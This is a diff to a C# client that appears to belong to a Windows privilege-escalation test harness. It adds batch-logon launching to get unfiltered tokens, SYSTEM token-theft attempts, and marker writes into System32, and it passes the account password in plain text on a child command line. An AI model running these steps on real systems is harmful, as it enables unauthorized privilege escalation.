@@ -30,6 +30,7 @@ internal static class Client
     private static string _machineAdminSid = string.Empty;
     private static string _otherSid = string.Empty;
     private static string _label = string.Empty;
+    private static string _password = string.Empty;
 
     public static Task<int> RunAsync(string[] args)
     {
@@ -42,6 +43,7 @@ internal static class Client
         _machineAdminSid = args.ElementAtOrDefault(7) ?? string.Empty;
         _otherSid = args.ElementAtOrDefault(8) ?? string.Empty;
         _label = args.ElementAtOrDefault(9) ?? string.Empty;
+        _password = args.ElementAtOrDefault(10) ?? string.Empty;
 
         try
         {
@@ -71,9 +73,26 @@ internal static class Client
 
             if (mode == "privtest")
             {
-                // Post-grant arm: the attacker's own fresh logon does the direct
-                // read and the SYSTEM token duplication; no broker is contacted.
+                // Post-grant arm: the attacker's own fresh *interactive* logon.
+                // UAC strips the high-value privileges from this filtered token.
                 RunPrivTest(self.Name, selfSid, selfIsAdmin, selfIsSystem, rounds);
+                Flush();
+                return Task.FromResult(0);
+            }
+
+            if (mode == "privlaunch")
+            {
+                // Attacker launches its own child with a non-interactive batch
+                // token (LogonUser BATCH) so the account's granted privileges
+                // are present in an unfiltered token.
+                RunPrivLaunch(selfSid, rounds);
+                Flush();
+                return Task.FromResult(0);
+            }
+
+            if (mode == "privbatch")
+            {
+                RunPrivBatch(self.Name, selfSid, selfIsAdmin, selfIsSystem, rounds);
                 Flush();
                 return Task.FromResult(0);
             }
@@ -521,8 +540,19 @@ internal static class Client
 
     private static void RunPrivTest(string selfName, string selfSid, bool selfIsAdmin, bool selfIsSystem, int rounds)
     {
+        RunPrivEffects("PRIVTEST", "privsysmark", "priv", selfName, selfSid, selfIsAdmin, selfIsSystem, rounds);
+    }
+
+    private static void RunPrivBatch(string selfName, string selfSid, bool selfIsAdmin, bool selfIsSystem, int rounds)
+    {
+        RunPrivEffects("PRIVBATCH", "batchsysmark", "batch", selfName, selfSid, selfIsAdmin, selfIsSystem, rounds);
+    }
+
+    private static void RunPrivEffects(string phase, string markerPrefix, string sysPrefix,
+        string selfName, string selfSid, bool selfIsAdmin, bool selfIsSystem, int rounds)
+    {
         Emit($"RUNTIME={Environment.Version} RID={RuntimeInformation.RuntimeIdentifier}");
-        Emit($"IDENTITY name={selfName} sid={selfSid} isAdmin={selfIsAdmin} isSystem={selfIsSystem}");
+        Emit($"IDENTITY name={selfName} sid={selfSid} isAdmin={selfIsAdmin} isSystem={selfIsSystem} phase={phase}");
         var enabled = new System.Collections.Generic.List<string>();
         foreach (string priv in Native.PrivilegeRights)
         {
@@ -530,7 +560,7 @@ internal static class Client
             bool en = Native.EnablePrivilege(priv);
             enabled.Add(priv + ":held=" + held + ":enabled=" + en);
         }
-        Emit("PRIVTOKENS " + string.Join(" ", enabled));
+        Emit($"PRIVTOKENS phase={phase} " + string.Join(" ", enabled));
 
         int backupRead = 0, backupWrite = 0, normalDenied = 0, theftOk = 0;
         string method = "none";
@@ -545,8 +575,9 @@ internal static class Client
 
             if (!CanRead(SystemPath(), SystemToken)) normalDenied++;
 
-            string marker = Path.Combine(_root, "out", $"privsysmark-{_train}-{i}.txt");
-            string sys = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.System), $"eop416r3-priv-sys-{_train}.txt");
+            string marker = Path.Combine(_root, "out", $"{markerPrefix}-{_train}-{i}.txt");
+            string sys = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.System),
+                $"eop416r3-{sysPrefix}-sys-{_train}.txt");
             bool started = Native.StartAsSystem(PayloadExe(), "run \"" + marker + "\" \"" + sys + "\"", out int pid, out string m, out string d);
             if (started)
             {
@@ -566,10 +597,33 @@ internal static class Client
                 }
             }
         }
-        Emit($"PRIVTEST_COUNTS runtime={Environment.Version} rounds={rounds} backupRead={backupRead}/{rounds} backupWrite={backupWrite}/{rounds} normalAclReadDenied={normalDenied}/{rounds} tokenTheft={theftOk}/{rounds} method={method}");
-        Emit($"PRIVTEST_DETAIL theftMethod={method} detail={detail.Replace("\r", " ").Replace("\n", " ")}");
-        string sample = MarkerText(Path.Combine(_root, "out", $"privsysmark-{_train}-0.txt"));
-        Emit($"PRIVTEST_SAMPLE {sample.Replace("\r", " ").Replace("\n", " | ")}");
+        Emit($"{phase}_COUNTS runtime={Environment.Version} rounds={rounds} backupRead={backupRead}/{rounds} backupWrite={backupWrite}/{rounds} normalAclReadDenied={normalDenied}/{rounds} tokenTheft={theftOk}/{rounds} method={method}");
+        Emit($"{phase}_DETAIL theftMethod={method} detail={detail.Replace("\r", " ").Replace("\n", " ")}");
+        string sample = MarkerText(Path.Combine(_root, "out", $"{markerPrefix}-{_train}-0.txt"));
+        Emit($"{phase}_SAMPLE {sample.Replace("\r", " ").Replace("\n", " | ")}");
+    }
+
+    private static void RunPrivLaunch(string selfSid, int rounds)
+    {
+        Emit($"RUNTIME={Environment.Version} RID={RuntimeInformation.RuntimeIdentifier}");
+        Emit($"PRIVLAUNCH_BEGIN user={Environment.UserName} sid={selfSid} rounds={rounds}");
+        string childOut = _outPath + ".batchp";
+        try { if (File.Exists(childOut)) File.Delete(childOut); } catch { }
+        string dll = typeof(Client).Assembly.Location;
+        string host = Environment.ProcessPath ?? "dotnet";
+        string childArgs = "\"" + dll + "\" client privbatch " + rounds + " eop416r3 \"" + _root + "\" \"" +
+                           childOut + "\" " + _train + " \"" + _machineAdminSid + "\" \"" + _otherSid + "\" " +
+                           _label + " \"" + _password + "\"";
+        bool ok = Native.StartBatchLogonProcess(Environment.UserName, _password, host, childArgs, 120000, out int pid, out string detail);
+        Emit($"PRIVLAUNCH ok={ok} pid={pid} detail={detail}");
+        if (File.Exists(childOut))
+        {
+            foreach (string line in File.ReadAllLines(childOut)) Emit("BATCH " + line);
+        }
+        else
+        {
+            Emit("BATCH_OUTPUT_MISSING " + childOut);
+        }
     }
 
     private static string AdminPath() => Path.Combine(_root, "protected", "admin-secret.txt");
